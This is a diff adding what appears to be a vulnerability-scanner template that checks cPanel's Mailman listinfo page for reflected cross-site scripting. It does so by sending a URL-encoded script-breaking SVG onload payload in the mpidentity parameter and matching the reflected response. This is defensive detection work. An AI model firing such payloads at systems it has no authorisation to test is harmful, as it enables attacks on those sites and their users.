@@ -1,0 +1,25 @@
+id: cpanel-mailman-xss
+info:
+  name: cPanel Mailman - Cross-Site Scripting
+  severity: medium
+  tags:
+  - xss
+  - cpanel
+  - mailman
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/mailman/listinfo?mpidentity=%3C/script%3E%3Csvg/onload=alert(document.domain)%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - </script><svg/onload=alert(document.domain)>
+    - mailman
+    - gnu-head-tiny
+  - type: status
+    status:
+    - 200
